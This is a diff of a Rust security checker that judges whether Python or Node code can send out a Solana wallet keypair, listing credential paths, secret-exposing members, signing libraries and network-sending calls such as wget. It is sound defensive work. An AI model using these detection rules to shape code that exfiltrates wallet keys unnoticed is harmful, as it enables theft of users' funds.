@@ -33,6 +33,7 @@
 //! judged, so an ordinary test run is never stopped for its size. Git is never run: `HEAD`'s tree
 //! is read from the object store ([`gitobj`]).
 
+use std::cell::RefCell;
 use std::collections::{HashMap, HashSet};
 use std::io::Read;
 use std::ops::Range;
@@ -456,11 +457,11 @@ fn inline_rules(text: &str, kind: Kind, dir: &Path, policy: &Policy) -> Option<V
 /// What Python or Node code `text`, given `inline`, gets for the key files it names and can send:
 /// the deny for naming a credential path ([`creddump::code_path_deny`]), as the same code given
 /// inline gets it. A Solana keypair ([`is_keypair`]) counts only when the code may send
-/// ([`may_send`]) and a line that names it sends ([`sent_directly`]), or the code makes no signer
-/// of it ([`SIGNS`]) and can send its text ([`calls::sends_text_of`]): code that loads the wallet
-/// to sign and calls a service is ordinary work. Nor does one the code only asks whether it is
-/// there ([`only_checked`]). Past the bound of the paths code is searched for, code that names a
-/// key file asks, as inline.
+/// ([`may_send`]), and a line that names it sends ([`sent_directly`]) or its key can reach a
+/// request or a program use by use ([`key_sent`]): code that loads the wallet to sign and calls a
+/// service is ordinary work. Nor does one the code only asks whether it is there
+/// ([`only_checked`]). Past the bound of the paths code is searched for, code that names a key file
+/// asks, as inline.
 fn keys_sent(text: &str, inline: &str, dir: &Path, kind: Kind) -> Option<Verdict> {
     let paths = match creddump::code_paths(&shell::parse(inline), dir) {
         Ok(paths) => paths,
@@ -468,7 +469,6 @@ fn keys_sent(text: &str, inline: &str, dir: &Path, kind: Kind) -> Option<Verdict
         // the text names a key file; past this bound other code is not judged.
         Err(_) => return names_a_key(text).map(too_many_paths),
     };
-    let signs = signs_with_it(text);
     let sends = may_send(text);
     // The paths as the scan reads them: `os.homedir() + "/x"` is `"~/x"` there.
     let read = creddump::code_as_read(text);
@@ -477,12 +477,99 @@ fn keys_sent(text: &str, inline: &str, dir: &Path, kind: Kind) -> Option<Verdict
         .filter(|path| {
             !is_keypair(path)
                 || (sends
-                    && (sent_directly(&read, path)
-                        || (!signs && calls::sends_text_of(&read, path)))
+                    && (sent_directly(&read, path) || key_sent(&read, path, kind))
                     && !only_checked(&read, path, kind))
         })
         .find_map(|path| creddump::code_path_deny(path, dir))
         .map(Verdict::Deny)
+}
+
+/// Whether code can send the key of the Solana keypair file `path` that it names, use by use
+/// ([`calls::sends_key_text`]). Its text goes to a request or to a program that sends it, as
+/// [`calls::sends_text_of`] follows it, past the calls that only read, decode or wrap it
+/// ([`PASSES`]), but where a use:
+/// - **loads a keypair** ([`SIGNS`]) with a library the code imports ([`Signers`]), into a
+///   variable or out of a function of the code's own ([`returned_by`]): the keypair signs and keeps
+///   the key; its secret ([`secret_taken`]: `kp.secretKey`, `bytes(kp)`) is the text again;
+/// - **signs** with the secret, given as the key of a library's signing call ([`SIGNS_WITH`]:
+///   `nacl.sign.detached(msg, kp.secretKey)`): nothing goes on; given as its message, it does;
+/// - **checks** that the file is there ([`check_at`]) and no check is changed
+///   ([`redefines_a_check`]): nothing goes on; a check the code replaces ([`Replaced`]) sends it;
+/// - **starts a program** ([`Starts`]): a Solana CLI ([`starts_a_solana_cli`]) signs with it; one
+///   that uploads (a name of [`names_a_network_program`]), or any in code that uploads or reaches
+///   the network, sends it.
+///
+/// A loader or a signing call the code makes itself, or takes from no library it imports, is any
+/// other call.
+fn key_sent(code: &str, path: &str, kind: Kind) -> bool {
+    use calls::{Holds, KeyUse};
+    let (comments, texts) = text_spans(code, kind);
+    let trusted =
+        !redefines_a_check(code, &texts, kind) && !spelled_otherwise(code, path, &comments);
+    let replaced = Replaced::of(code, &texts);
+    let statements = statements(code);
+    let imported = imports(code, &statements);
+    let starts = Starts::of(&imported);
+    let signers = Signers::of(code, &texts, kind, &imported, &statements);
+    let away = names_a_network_program(code) || envread::code_reaches_network(code);
+    calls::sends_key_text(code, path, |value| {
+        let (at, end) = (value.at, value.end);
+        // `with open(path) as f:` names `f`, which is no use of it.
+        if code[..at].trim_end().ends_with(" as") {
+            return KeyUse::Kept;
+        }
+        // A keypair goes on in a variable it is all of, or out of a function of the code's own
+        // that returns it; given to a call, it signs.
+        if value.holds == Holds::Wallet && !secret_taken(code, &texts, at, end) {
+            if assigned_whole(code, at, end) {
+                return KeyUse::Keypair;
+            }
+            return match returned_by(code, at) {
+                Some(function) => KeyUse::KeypairsIn(given_by(code, function)),
+                None => KeyUse::Kept,
+            };
+        }
+        let brackets = calls::around(code, at);
+        let call = brackets
+            .iter()
+            .find(|b| !b.function.is_empty() && !PASSES.contains(&last_name(b.function)));
+        let checked = check_at(code, at, end);
+        if replaced.runs(call, checked) {
+            return KeyUse::Sent;
+        }
+        if trusted && checked.is_some() {
+            return KeyUse::Kept;
+        }
+        let Some(call) = call else {
+            return KeyUse::Any;
+        };
+        let loads = loads_a_keypair(call.function) && signers.trusts(call, Trust::Loads);
+        let signs = SIGNS_WITH.contains(&last_name(call.function))
+            && call.argument > 0
+            && signers.trusts(call, Trust::Signs);
+        if loads {
+            let end = call.start + call.text.len();
+            if secret_taken(code, &texts, call.start, end) {
+                return KeyUse::Any;
+            }
+            if assigned_whole(code, call.start, end) {
+                return KeyUse::Keypair;
+            }
+            // Returned by a function of the code's own: its calls give the keypair.
+            return match returned_by(code, call.start) {
+                Some(function) => KeyUse::KeypairsIn(given_by(code, function)),
+                None => KeyUse::Kept,
+            };
+        }
+        if signs {
+            return KeyUse::Kept;
+        }
+        match starts.runs(code, call) {
+            true if starts_a_solana_cli(code, call, path) => KeyUse::Kept,
+            true if names_a_network_program(call.text) || away => KeyUse::Sent,
+            _ => KeyUse::Any,
+        }
+    })
 }
 
 /// Calls that only ask whether a file is there, or what its metadata is, given it first: Node's
@@ -548,9 +635,8 @@ fn only_checked(read: &str, path: &str, kind: Kind) -> bool {
         .map(|(at, _)| at)
         .filter(outside)
         .collect();
-    let named = read.match_indices(name).map(|(at, _)| at).filter(outside);
     if mentions.is_empty()
-        || named.count() != mentions.len()
+        || spelled_otherwise(read, path, &comments)
         || redefines_a_check(read, &texts, kind)
     {
         return false;
@@ -566,6 +652,20 @@ fn only_checked(read: &str, path: &str, kind: Kind) -> bool {
         assigned(&read[..start], &read[end..])
             .is_some_and(|(variable, set)| uses_only_checked(read, variable, set, &texts))
     })
+}
+
+/// Whether code outside its `comments` names the file of `path` more often than it spells `path`
+/// (`~/.config//solana/id.json` beside `~/.config/solana/id.json`): it may read it another way.
+fn spelled_otherwise(code: &str, path: &str, comments: &[Range<usize>]) -> bool {
+    let name = path.rsplit(['/', '\\']).next().unwrap_or_default();
+    let outside = |at: &usize| !secrets::in_spans(comments, *at);
+    let count = |text: &str| {
+        code.match_indices(text)
+            .map(|(at, _)| at)
+            .filter(outside)
+            .count()
+    };
+    count(name) != count(path)
 }
 
 /// Where code is text for `kind` ([`calls::texts`]): its comments, and its comments and strings.
@@ -811,7 +911,8 @@ fn binds_fs(statement: &str) -> bool {
 /// ([`only_checked`]). Its comments and strings (`texts`) are no code. That is when it:
 /// - defines or sets a name a check is called by ([`CHECK_NAMES`]: `function existsSync`,
 ///   `def exists`, `os.path.exists = …`, `{existsSync: …}`, `existsSync(p) {`), or names one in a
-///   string (`setattr(os.path, "exists", …)`, `mock.patch("os.path.exists", …)`);
+///   string (`setattr(os.path, "exists", …)`, `mock.patch("os.path.exists", …)`); a variable of a
+///   check's name changes no check (`const promises = …`, `exists = False`);
 /// - can change code or read a variable at run time: a Python builtin of [`PY_BUILTINS`] or
 ///   `vars()`, a module of [`PY_MODULES`], a name of [`PY_BY_NAME`] in code or a string,
 ///   `sys.modules` or `import *`, JavaScript of [`JS_REFLECTION`], a dunder other than [`DUNDERS`];
@@ -823,7 +924,10 @@ fn redefines_a_check(code: &str, texts: &[Range<usize>], kind: Kind) -> bool {
         let before = code[..at].trim_end();
         let after = code[end..].trim_start_matches([' ', '\t']);
         let word = before.rsplit(|c: char| !part(c)).next().unwrap_or_default();
-        let set = after.starts_with('=') && !after.starts_with("==") && !after.starts_with("=>");
+        let set = before.ends_with('.')
+            && after.starts_with('=')
+            && !after.starts_with("==")
+            && !after.starts_with("=>");
         let kept = set
             && CHECKS
                 .iter()
@@ -953,11 +1057,119 @@ fn module_held(code: &str, texts: &[Range<usize>], kind: Kind) -> bool {
     }
 }
 
-/// Code that loads a keypair to sign with, lowercase: a client's keypair or signer from its bytes or
-/// file, the Solana CLI's keypair options, Anchor's wallet variable.
+/// The checks code replaces with code of its own ([`CHECK_NAMES`]), which a call of them then runs.
+struct Replaced {
+    /// The names it defines a function or a method by, or gives a variable (`def exists`,
+    /// `exists = f`): a call by that name runs it, but for one on what a check is called on
+    /// (`os.path.exists`, [`CHECK_MODULES`]).
+    own: Vec<&'static str>,
+    /// The checks it sets on what they are called on (`os.path.exists = f`, `fs.existsSync = f`), or
+    /// names in a string it sets a field by (`setattr(os.path, "exists", f)`, `fs['existsSync'] = f`,
+    /// `mock.patch("os.path.exists", f)`): any call of them runs it.
+    set: Vec<&'static str>,
+}
+
+/// What the checks are called on ([`CHECKS`], [`PATH_CHECKS`]).
+const CHECK_MODULES: &[&str] = &[
+    "os",
+    "os.path",
+    "path",
+    "fs",
+    "fs.promises",
+    "Path",
+    "pathlib",
+    "pathlib.Path",
+];
+
+/// Calls that set a field of an object by its name given in a string (`monkeypatch.setattr`,
+/// `mock.patch.object`).
+const SETS_BY_NAME: &[&str] = &["setattr", "defineProperty", "Reflect.set", "patch.object"];
+
+impl Replaced {
+    /// The checks `code` replaces. Its comments and strings (`texts`) are no code.
+    fn of(code: &str, texts: &[Range<usize>]) -> Replaced {
+        let part = |c: char| c.is_alphanumeric() || matches!(c, '_' | '$');
+        let given = |after: &str| {
+            let after = after.trim_start_matches([' ', '\t']);
+            after.starts_with('=') && !after.starts_with("==") && !after.starts_with("=>")
+        };
+        let mut replaced = Replaced {
+            own: Vec::new(),
+            set: Vec::new(),
+        };
+        for name in CHECK_NAMES {
+            for (at, end) in code_words(code, name, texts) {
+                let before = code[..at].trim_end();
+                let after = code[end..].trim_start_matches([' ', '\t']);
+                let word = before.rsplit(|c: char| !part(c)).next().unwrap_or_default();
+                let method = after.starts_with('(')
+                    && after
+                        .find(')')
+                        .is_some_and(|close| after[close + 1..].trim_start().starts_with('{'));
+                let defined = matches!(word, "def" | "function" | "class") || method;
+                // `self.exists = …` is a field of the code's own object.
+                let object = before.strip_suffix('.');
+                let receiver =
+                    object.map(|o| o.rsplit(|c: char| !part(c)).next().unwrap_or_default());
+                match receiver {
+                    Some(r) if given(after) && !matches!(r, "self" | "this") => {
+                        replaced.set.push(name)
+                    }
+                    None if defined || given(after) => replaced.own.push(name),
+                    _ => {}
+                }
+            }
+        }
+        for span in texts {
+            let quote = code[..span.start]
+                .chars()
+                .next_back()
+                .filter(|c| matches!(c, '"' | '\'' | '`'));
+            let Some(quote) = quote.filter(|q| code[span.end..].starts_with(*q)) else {
+                continue;
+            };
+            let text = &code[span.clone()];
+            let check = CHECK_NAMES.iter().find(|name| {
+                text.strip_suffix(**name)
+                    .is_some_and(|rest| rest.is_empty() || rest.ends_with('.'))
+            });
+            let Some(check) = check else {
+                continue;
+            };
+            let after = code[span.end + quote.len_utf8()..].trim_start();
+            let subscript = after.strip_prefix(']').is_some_and(given);
+            let statement = statement_at(code, span.start);
+            if text.len() > check.len()
+                || subscript
+                || SETS_BY_NAME.iter().any(|call| statement.contains(call))
+            {
+                replaced.set.push(check);
+            }
+        }
+        replaced
+    }
+
+    /// Whether a value given to `call`, or to the check `checked` ([`check_at`]), goes to code that
+    /// replaced a check.
+    fn runs(&self, call: Option<&calls::Bracket>, checked: Option<&str>) -> bool {
+        let set = |name: &str| self.set.contains(&name);
+        let own = |name: &str| self.own.contains(&name);
+        let called = call.is_some_and(|call| {
+            let (object, name) = call
+                .function
+                .rsplit_once('.')
+                .unwrap_or(("", call.function));
+            set(name) || (own(name) && !CHECK_MODULES.contains(&object))
+        });
+        called || checked.is_some_and(set)
+    }
+}
+
+/// Calls that make a keypair or a signer of the key they are given, lowercase: a client's keypair or
+/// signer from its bytes or file. One counts only on a name the code takes from a module
+/// ([`Signers`]).
 const SIGNS: &[&str] = &[
     "keypair.from",
-    "keypair::from",
     "fromsecretkey",
     "createkeypairsignerfrom",
     "createkeypairfrom",
@@ -965,10 +1177,453 @@ const SIGNS: &[&str] = &[
     "loadkeypairsignerfromfile",
     "getkeypairfromfile",
     "read_keypair_file",
-    "--keypair",
-    "--fee-payer",
-    "anchor_wallet",
 ];
+
+/// The libraries whose signing calls ([`SIGNS_WITH`]) sign: Solana's clients, and the ed25519
+/// libraries they sign with.
+const SIGNING_LIBRARIES: &[&str] = &[
+    "@solana/web3.js",
+    "@solana/kit",
+    "@coral-xyz/anchor",
+    "solders",
+    "solana",
+    "tweetnacl",
+    "@noble/ed25519",
+    "@noble/curves",
+];
+
+/// The Python packages whose loaders ([`SIGNS`]) load: Python's import text does not tell a
+/// package from a file beside the script, so only these.
+const PYTHON_SDKS: &[&str] = &["solders", "solana", "anchorpy", "solathon"];
+
+/// Whether a module, as code imports it, is one of `list`: `'@noble/curves/ed25519'` is
+/// `@noble/curves`, `solders.keypair` is `solders`.
+fn is_one_of(list: &[&str], module: &str) -> bool {
+    let module = module.trim().trim_matches(['\'', '"', '`']);
+    list.iter().any(|library| {
+        module
+            .strip_prefix(library)
+            .is_some_and(|rest| rest.is_empty() || rest.starts_with(['/', '.']))
+    })
+}
+
+/// What a name code takes from a module is trusted for.
+#[derive(Clone, Copy, Debug, PartialEq, Eq, PartialOrd, Ord)]
+enum Trust {
+    /// A loader of it ([`SIGNS`]) loads a keypair.
+    Loads,
+    /// A signing call of it ([`SIGNS_WITH`]) signs too.
+    Signs,
+}
+
+/// What a module code imports is trusted for: in Node, a package (a module not named by a path,
+/// `./`, `../` or `/`, or a URL) loads; in Python, a package of [`PYTHON_SDKS`] loads. One of
+/// [`SIGNING_LIBRARIES`] signs as well.
+fn trust_of(module: &str, kind: Kind) -> Option<Trust> {
+    let name = module.trim().trim_matches(['\'', '"', '`']);
+    let loads = match kind {
+        Kind::Python => is_one_of(PYTHON_SDKS, name),
+        _ => {
+            let url =
+                name.contains("://") || name.starts_with("data:") || name.starts_with("file:");
+            !name.is_empty() && !name.starts_with(['.', '/']) && !url
+        }
+    };
+    match (loads, is_one_of(SIGNING_LIBRARIES, name)) {
+        (false, _) => None,
+        (true, false) => Some(Trust::Loads),
+        (true, true) => Some(Trust::Signs),
+    }
+}
+
+/// What [`Signers`] found of a name.
+#[derive(Clone, Copy, PartialEq, Eq, Hash)]
+enum Found {
+    Made,
+    Set,
+    Defined,
+}
+
+/// What code loads and signs with ([`SIGNS`], [`SIGNS_WITH`]): the names it takes from a module
+/// ([`trust_of`], [`imports`]), or takes a part of one into (`const { Keypair } = anchor.web3`), or
+/// in Node gives what a call of one returns, for loaders (`const umi = createUmi(rpc)`); and none of
+/// whose names it makes itself ([`Signers::made`], [`Signers::set`], [`Signers::defined`]).
+struct Signers<'a> {
+    code: &'a str,
+    /// Its comments and strings.
+    texts: &'a [Range<usize>],
+    kind: Kind,
+    /// The names it has from a module, each with what it is trusted for and the statements that
+    /// give it.
+    names: HashMap<&'a str, (Trust, Vec<Range<usize>>)>,
+    /// The names it imports from modules trusted for nothing.
+    others: HashSet<&'a str>,
+    /// Its imports and the statements that take an object apart (`const { a } = …`).
+    patterns: Vec<Range<usize>>,
+    /// What [`Signers::made`], [`Signers::set`] and [`Signers::defined`] found of a name.
+    found: RefCell<HashMap<(&'a str, Found), bool>>,
+}
+
+/// Calls that set the fields of an object from another's, beside [`SETS_BY_NAME`].
+const SETS_FIELDS: &[&str] = &["Object.assign", "defineProperties"];
+
+/// The most times a name is given a part of one that has it, or what a call of one returns
+/// (`anchor`, then `web3`, then `Keypair`).
+const MOST_PARTS: usize = 3;
+
+/// The most uses of a name [`Signers`] looks at; past them, the code makes it itself.
+const MOST_USES: usize = 256;
+
+impl<'a> Signers<'a> {
+    /// What `code` of `kind` loads and signs with, given what it imports ([`imports`]) and its
+    /// [`statements`]. Its comments and strings (`texts`) are no code.
+    fn of(
+        code: &'a str,
+        texts: &'a [Range<usize>],
+        kind: Kind,
+        imported: &[Import<'a>],
+        statements: &[Range<usize>],
+    ) -> Signers<'a> {
+        let mut names: HashMap<&str, (Trust, Vec<Range<usize>>)> = HashMap::new();
+        let mut others = HashSet::new();
+        for import in imported {
+            match trust_of(import.module, kind) {
+                Some(trust) => {
+                    let (held, given) = names.entry(import.local).or_insert((trust, Vec::new()));
+                    *held = (*held).min(trust);
+                    given.push(import.statement.clone());
+                }
+                None => {
+                    others.insert(import.local);
+                }
+            }
+        }
+        // A part of one taken into a name keeps its trust (`const { Keypair } = anchor.web3`,
+        // `web3 = anchor.web3`); in Node, what a call of one returns, maybe called on in turn,
+        // loads (`const umi = createUmi(rpc).use(plugin())`).
+        let parts: Vec<(&Range<usize>, &str, bool, Vec<&str>)> = statements
+            .iter()
+            .filter_map(|statement| {
+                let text = &code[statement.clone()];
+                let text = ["const ", "let ", "var "]
+                    .iter()
+                    .find_map(|word| text.strip_prefix(word))
+                    .unwrap_or(text);
+                let (target, value) = text.split_once('=')?;
+                let value = value.trim();
+                let value = value.strip_prefix("await ").map_or(value, str::trim_start);
+                let part = |c: char| c.is_alphanumeric() || matches!(c, '_' | '$' | '.');
+                let (path, rest) = value.split_at(value.find(|c| !part(c)).unwrap_or(value.len()));
+                let called = rest.starts_with('(');
+                let taken = rest.is_empty() || called;
+                if target.ends_with(['!', '<', '>', '=']) || !taken || !path.split('.').all(is_name)
+                {
+                    return None;
+                }
+                let target = target.trim();
+                let locals = match target.strip_prefix('{') {
+                    Some(list) => list
+                        .trim_end_matches('}')
+                        .split(',')
+                        .map(|item| aliased(item).1)
+                        .collect(),
+                    // `const umi: Umi = …`
+                    None => vec![target.split(':').next().unwrap_or(target).trim()],
+                };
+                Some((statement, path.split('.').next()?, called, locals))
+            })
+            .collect();
+        for _ in 0..MOST_PARTS {
+            let mut more = false;
+            for (statement, root, called, locals) in &parts {
+                let Some(&(trust, _)) = names.get(root) else {
+                    continue;
+                };
+                let trust = match (called, kind) {
+                    (false, _) => trust,
+                    (true, Kind::Node) => Trust::Loads,
+                    (true, _) => continue,
+                };
+                for local in locals.iter().filter(|local| is_name(local)) {
+                    let (held, given) = names.entry(local).or_insert((trust, Vec::new()));
+                    if !given.contains(*statement) {
+                        *held = (*held).min(trust);
+                        given.push((*statement).clone());
+                        more = true;
+                    }
+                }
+            }
+            if !more {
+                break;
+            }
+        }
+        let patterns = statements.iter().filter(|statement| {
+            let text = &code[(*statement).clone()];
+            ["import ", "export ", "const {", "let {", "var {"]
+                .iter()
+                .any(|word| text.starts_with(word))
+        });
+        Signers {
+            code,
+            texts,
+            kind,
+            names,
+            others,
+            patterns: patterns.cloned().collect(),
+            found: RefCell::new(HashMap::new()),
+        }
+    }
+
+    /// Whether `call` is a function of a module trusted for `need`: the code has what it is called
+    /// on from the module, maybe through a part of it or a call of it ([`Signers::of`]), and makes
+    /// none of its names itself (`nacl.sign.detached(…)` after `const nacl = require('tweetnacl')`,
+    /// `require('tweetnacl').sign.detached(…)`).
+    fn trusts(&self, call: &calls::Bracket<'a>, need: Trust) -> bool {
+        let members = match call.function.strip_prefix('.') {
+            Some(members) => {
+                let before = self.code[..call.start].trim_end().strip_suffix(')');
+                let module = before.and_then(|before| before.rsplit_once("require("));
+                let trust = module.and_then(|(_, module)| trust_of(module, self.kind));
+                if !trust.is_some_and(|trust| trust >= need) {
+                    return false;
+                }
+                members
+            }
+            None => {
+                let (root, members) = call.function.split_once('.').unwrap_or((call.function, ""));
+                let trusted = self
+                    .names
+                    .get(root)
+                    .is_some_and(|&(trust, _)| trust >= need);
+                if !trusted || self.made(root) {
+                    return false;
+                }
+                members
+            }
+        };
+        !members
+            .split('.')
+            .filter(|member| !member.is_empty())
+            .any(|member| self.set(member) || self.defined(member))
+    }
+
+    /// Whether the code makes the name `root` itself, beside having it from a module: imports it
+    /// from one trusted for nothing, defines it (`function nacl`, `def Keypair`, `class Keypair`),
+    /// takes it as a parameter or a loop's variable, gives it a value (`const nacl = { … }`,
+    /// `nacl = …`, [`assigned_at`]), or sets it as a field ([`Signers::set`]).
+    fn made(&self, root: &'a str) -> bool {
+        if let Some(&found) = self.found.borrow().get(&(root, Found::Made)) {
+            return found;
+        }
+        let code = self.code;
+        let part = |c: char| c.is_alphanumeric() || matches!(c, '_' | '$');
+        let given = |at: usize| {
+            self.names
+                .get(root)
+                .is_some_and(|(_, given)| given.iter().any(|statement| statement.contains(&at)))
+        };
+        let uses: Vec<(usize, usize)> = code_words(code, root, self.texts)
+            .filter(|&(at, _)| !code[..at].trim_end().ends_with('.') && !given(at))
+            .take(MOST_USES + 1)
+            .collect();
+        let defined = uses.iter().any(|&(at, end)| {
+            let before = code[..at].trim_end();
+            let word = before.rsplit(|c: char| !part(c)).next().unwrap_or_default();
+            let bound = matches!(
+                word,
+                "def" | "function" | "class" | "for" | "const" | "let" | "var"
+            ) || (word == "as"
+                && ["with ", "except "]
+                    .iter()
+                    .any(|w| statement_at(code, at).starts_with(w)));
+            bound || calls::is_parameter(&code[..at], &code[end..]) || assigned_at(code, at)
+        });
+        let made =
+            self.others.contains(root) || uses.len() > MOST_USES || defined || self.set(root);
+        self.found.borrow_mut().insert((root, Found::Made), made);
+        made
+    }
+
+    /// Whether the code sets a field named `name` on something: as a member (`x.detached = …`), by
+    /// a string in a subscript (`x['detached'] = …`), or names it, in a string or not, where a call
+    /// sets fields by name or from another object ([`SETS_BY_NAME`], [`SETS_FIELDS`]:
+    /// `setattr(Keypair, 'from_bytes', …)`, `Object.assign(nacl.sign, { detached })`).
+    fn set(&self, name: &'a str) -> bool {
+        if let Some(&found) = self.found.borrow().get(&(name, Found::Set)) {
+            return found;
+        }
+        let code = self.code;
+        let sets = |at: usize| {
+            let statement = statement_at(code, at);
+            SETS_BY_NAME
+                .iter()
+                .chain(SETS_FIELDS)
+                .any(|call| statement.contains(call))
+        };
+        let uses: Vec<(usize, usize)> = code_words(code, name, self.texts)
+            .take(MOST_USES + 1)
+            .collect();
+        let member = uses.iter().any(|&(at, end)| {
+            (code[..at].trim_end().ends_with('.') && is_assignment(&code[end..])) || sets(at)
+        });
+        let named = self.texts.iter().any(|span| {
+            let quote = code[..span.start]
+                .chars()
+                .next_back()
+                .filter(|c| matches!(c, '"' | '\'' | '`'));
+            let Some(quote) = quote.filter(|q| code[span.end..].starts_with(*q)) else {
+                return false;
+            };
+            let after = code[span.end + quote.len_utf8()..].trim_start();
+            code[span.clone()] == *name
+                && (after.strip_prefix(']').is_some_and(is_assignment) || sets(span.start))
+        });
+        let set = uses.len() > MOST_USES || member || named;
+        self.found.borrow_mut().insert((name, Found::Set), set);
+        set
+    }
+
+    /// Whether Node code defines a member named `name` itself, anywhere: a function or a method of
+    /// that name (`function detached`, `fromSecretKey(b) { … }`, `static fromSecretKey`), a key of
+    /// an object (`{ fromSecretKey: … }`, `{ detached }`, but not an import or a pattern that takes
+    /// it out of one) or a field of a class (`fromSecretKey = …`). In Python, [`Signers::set`] is
+    /// all a member takes: a `def from_bytes` of the script's own class is its own.
+    fn defined(&self, name: &'a str) -> bool {
+        if self.kind == Kind::Python {
+            return false;
+        }
+        if let Some(&found) = self.found.borrow().get(&(name, Found::Defined)) {
+            return found;
+        }
+        let code = self.code;
+        let part = |c: char| c.is_alphanumeric() || matches!(c, '_' | '$');
+        let pattern = |at: usize| {
+            self.patterns
+                .iter()
+                .any(|statement| statement.contains(&at))
+        };
+        let uses: Vec<(usize, usize)> = code_words(code, name, self.texts)
+            .take(MOST_USES + 1)
+            .collect();
+        let defines = uses.iter().any(|&(at, end)| {
+            let before = code[..at].trim_end();
+            let after = code[end..].trim_start_matches([' ', '\t']);
+            if before.ends_with('.') {
+                return false;
+            }
+            let word = before.trim_end_matches('*').trim_end();
+            let word = word.rsplit(|c: char| !part(c)).next().unwrap_or_default();
+            let keyword = matches!(
+                word,
+                "function" | "class" | "static" | "get" | "set" | "async"
+            );
+            let method = after.starts_with('(')
+                && after
+                    .find(')')
+                    .is_some_and(|close| after[close + 1..].trim_start().starts_with('{'));
+            let keyed = after.starts_with(':') && !after.starts_with("::");
+            let short = before.ends_with(['{', ',']) && after.starts_with(['}', ',']);
+            keyword || method || is_assignment(after) || ((keyed || short) && !pattern(at))
+        });
+        let defined = uses.len() > MOST_USES || defines;
+        self.found
+            .borrow_mut()
+            .insert((name, Found::Defined), defined);
+        defined
+    }
+}
+
+/// Whether code after a name gives it a value: `= …`, but not `==` or `=>`.
+fn is_assignment(after: &str) -> bool {
+    let after = after.trim_start_matches([' ', '\t']);
+    after.starts_with('=') && !after.starts_with("==") && !after.starts_with("=>")
+}
+
+/// Whether the word at `at` is in what its statement gives a value to, outside brackets
+/// (`nacl = …`, `const { Keypair } = …`), and no type it is given (`kp: Keypair = …`).
+fn assigned_at(code: &str, at: usize) -> bool {
+    let start = code[..at].rfind(['\n', ';']).map_or(0, |i| i + 1);
+    let end = code[at..].find(['\n', ';']).map_or(code.len(), |i| at + i);
+    let target = code[start..at].trim_start();
+    let declared = ["const ", "let ", "var "]
+        .iter()
+        .find_map(|word| target.strip_prefix(word))
+        .unwrap_or(target);
+    if declared.contains(':') && !declared.contains("::") && !declared.starts_with(['{', '[']) {
+        return false;
+    }
+    let mut depth = 0i32;
+    let mut previous = ' ';
+    for (i, c) in code[start..end].char_indices() {
+        let next = code[start + i + c.len_utf8()..].chars().next();
+        match c {
+            '(' | '[' | '{' => depth += 1,
+            ')' | ']' | '}' => depth -= 1,
+            '=' if start + i > at
+                && depth <= 0
+                && !matches!(previous, '=' | '!' | '<' | '>')
+                && !matches!(next, Some('=' | '>')) =>
+            {
+                return true
+            }
+            _ => {}
+        }
+        previous = c;
+    }
+    false
+}
+
+/// Calls that only read, decode or wrap the value they are given, by their last name: a key goes
+/// through them to the call it is given to.
+const PASSES: &[&str] = &[
+    "readFileSync",
+    "readFile",
+    "open",
+    "Path",
+    "expanduser",
+    "abspath",
+    "realpath",
+    "normpath",
+    "resolve",
+    "join",
+    "fspath",
+    "read_text",
+    "read_bytes",
+    "parse",
+    "load",
+    "loads",
+    "from",
+    "bytes",
+    "bytearray",
+    "str",
+    "String",
+    "toString",
+    "decode",
+    "encode",
+    "b58decode",
+    "b58encode",
+    "stringify",
+    "dumps",
+    "Uint8Array",
+    "Buffer",
+];
+
+/// Calls of a library of [`SIGNING_LIBRARIES`] that sign with the key they are given after the
+/// message, by their last name: `nacl.sign.detached(msg, key)`, `nacl.sign(msg, key)`, noble's `sign`
+/// and `signAsync`. What they give back holds none of the key; tweetnacl's `sign` gives back the
+/// message too.
+const SIGNS_WITH: &[&str] = &["detached", "sign", "signAsync", "signMessage"];
+
+/// The last name of a function: `run` of `subprocess.run`.
+fn last_name(function: &str) -> &str {
+    function.rsplit('.').next().unwrap_or(function)
+}
+
+/// Whether a function makes a keypair or a signer of the key it is given ([`SIGNS`]).
+fn loads_a_keypair(function: &str) -> bool {
+    let lower = function.to_ascii_lowercase();
+    SIGNS.iter().any(|call| lower.contains(call))
+}
 
 /// Calls that send what they are given, or run a program that may, lowercase.
 const SENDS: &[&str] = &[
@@ -991,10 +1646,195 @@ const SENDS: &[&str] = &[
     "wget",
 ];
 
-/// Whether code loads a keypair to sign with ([`SIGNS`]).
-fn signs_with_it(text: &str) -> bool {
-    let lower = text.to_ascii_lowercase();
-    SIGNS.iter().any(|call| lower.contains(call))
+/// The members a keypair gives its secret by: web3.js's `secretKey` and `_keypair`, solana-py's
+/// `secret_key`, solders' `secret()` and `to_bytes_array()`, the Rust SDK's `to_base58_string()`.
+const SECRET_PARTS: &[&str] = &[
+    ".secretKey",
+    ".secret_key",
+    "._keypair",
+    ".secret()",
+    ".to_bytes_array()",
+    ".to_base58_string()",
+];
+
+/// Calls that make bytes or a text of the whole value they are given, by their last name: `bytes`,
+/// `JSON.stringify`, `json.dumps`, `pickle.dumps`, `Buffer.from`, `Object.values`.
+const SERIALIZES: &[&str] = &[
+    "bytes",
+    "str",
+    "repr",
+    "stringify",
+    "String",
+    "dumps",
+    "from",
+    "values",
+    "entries",
+];
+
+/// Methods that make bytes or a text of the value they are called on.
+const SERIALIZES_ITSELF: &[&str] = &[".to_bytes(", ".to_json(", ".__bytes__("];
+
+/// Whether the keypair code holds at `start..end` gives its secret there: a member that holds it
+/// ([`SECRET_PARTS`], [`SERIALIZES_ITSELF`]), or the keypair whole given to a call that makes bytes
+/// or a text of it, maybe in a list or an object ([`SERIALIZES`]: `bytes(kp)`,
+/// `JSON.stringify({key: kp})`), or put into a string (`f"{kp}"`, `` `${kp}` ``; strings are among
+/// `texts`). Given to another call first (`bytes(Transaction([kp], …))`), it signs.
+fn secret_taken(code: &str, texts: &[Range<usize>], start: usize, end: usize) -> bool {
+    let part = |c: char| c.is_alphanumeric() || matches!(c, '_' | '$');
+    let after = &code[end..];
+    // `kp?.secretKey`
+    let member = after.strip_prefix('?').unwrap_or(after);
+    let member = SECRET_PARTS
+        .iter()
+        .chain(SERIALIZES_ITSELF)
+        .filter_map(|part| member.strip_prefix(part).map(|rest| (part, rest)))
+        .any(|(found, rest)| found.ends_with(['(', ')']) || !rest.starts_with(part));
+    let whole = !after.starts_with(['.', '[', '(', '?']);
+    let call = calls::around(code, start)
+        .into_iter()
+        .find(|b| !b.function.is_empty());
+    let serialized = whole && call.is_some_and(|b| SERIALIZES.contains(&last_name(b.function)));
+    let before = code[..start].trim_end();
+    let brace = before.len().checked_sub(1);
+    let filled = before.ends_with('{')
+        && after.starts_with('}')
+        && texts.iter().any(|text| Some(text.end) == brace);
+    member || serialized || filled
+}
+
